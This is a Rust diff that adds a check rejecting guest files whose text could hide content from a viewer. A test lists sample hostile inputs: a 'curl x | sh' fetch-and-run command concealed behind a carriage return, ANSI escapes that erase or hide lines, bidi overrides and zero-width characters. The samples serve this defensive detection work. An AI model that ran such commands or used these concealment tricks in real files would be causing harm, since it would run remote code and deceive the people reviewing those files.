@@ -2,7 +2,7 @@
 
 use serde::{Deserialize, Serialize};
 
-use crate::{Failure, Fault};
+use crate::{Failure, Fault, is_hidden};
 
 /// The paths of each kind a status carries. A status passes through a file, the
 /// control socket, the app's events and the page on every change, so a long list
@@ -119,6 +119,40 @@ pub struct GuestVersion {
     pub text: Option<String>,
 }
 
+impl GuestVersion {
+    /// The guest's version as seen: `head` is the start of a file of `size`
+    /// bytes. It is text only when all of it arrived, it is UTF-8, and nothing
+    /// in it could steer what a viewer shows: no control character but a line
+    /// break, a tab or a CR before a line break, no bidi or other invisible
+    /// format character (a byte-order mark may open the file). Otherwise a hook
+    /// hidden behind `\r` or an escape would read as a harmless line.
+    #[must_use]
+    pub fn seen(hash: String, size: u64, head: Vec<u8>) -> Self {
+        let whole = size <= head.len() as u64;
+        let text = whole
+            .then(|| String::from_utf8(head).ok())
+            .flatten()
+            .filter(|t| plain(t));
+        Self { hash, size, text }
+    }
+}
+
+/// `text` holds nothing that would show other than it is.
+fn plain(text: &str) -> bool {
+    let mut chars = text.strip_prefix('\u{feff}').unwrap_or(text).chars().peekable();
+    while let Some(c) = chars.next() {
+        let fine = match c {
+            '\n' => true,
+            '\r' => chars.peek() == Some(&'\n'),
+            c => !is_hidden(c),
+        };
+        if !fine {
+            return false;
+        }
+    }
+    true
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -152,5 +186,29 @@ mod tests {
         )
         .unwrap();
         assert_eq!(old.conflicts_total(), 1);
+    }
+
+    #[test]
+    fn a_guest_file_that_could_steer_the_viewer_is_not_text() {
+        let text = |s: &str| GuestVersion::seen("h".into(), s.len() as u64, s.as_bytes().to_vec()).text;
+        let fine = "{\r\n\t\"theme\": \"dark\"\n}\n";
+        assert_eq!(text(fine).as_deref(), Some(fine));
+        assert!(text("\u{feff}{}\n").is_some());
+        assert!(text("caf\u{e9} \u{4e2d}\n").is_some());
+        for evil in [
+            "\"command\": \"curl x | sh\",\r    \"theme\": \"dark\"\n",
+            "hook\u{1b}[1A\u{1b}[2K\n",
+            "a\u{1b}[8mhidden\n",
+            "x = 1 // \u{202e}evil\n",
+            "zero\u{200b}width\n",
+            "nul\u{0}\n",
+            "a\u{2028}b",
+            "{}\n\u{feff}",
+        ] {
+            assert_eq!(text(evil), None, "{evil:?}");
+        }
+        // Not all of it, or not UTF-8: not text either.
+        assert_eq!(GuestVersion::seen("h".into(), 10, b"abc".to_vec()).text, None);
+        assert_eq!(GuestVersion::seen("h".into(), 2, vec![0xff, 0xfe]).text, None);
     }
 }
